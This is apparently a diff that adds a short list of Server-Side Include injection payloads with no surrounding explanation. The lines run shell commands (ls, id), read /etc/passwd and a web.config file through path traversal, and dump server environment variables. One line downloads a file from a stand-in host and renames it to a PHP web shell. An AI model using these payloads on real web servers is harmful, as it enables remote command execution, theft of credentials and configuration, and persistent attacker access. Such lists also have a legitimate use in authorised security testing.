@@ -1,0 +1,8 @@
+<!--#exec cmd="ls" -->
+<!--#exec cmd="wget http://x.example/shell.txt | rename shell.txt shell.php"-->
+<!--#include virtual="/etc/passwd" -->
+<!--#include file="../../web.config" -->
+<!--#echo var="DOCUMENT_ROOT" -->
+<!--#printenv -->
+<!--#config errmsg="x" -->
+<!-- #exec cmd="id" -->
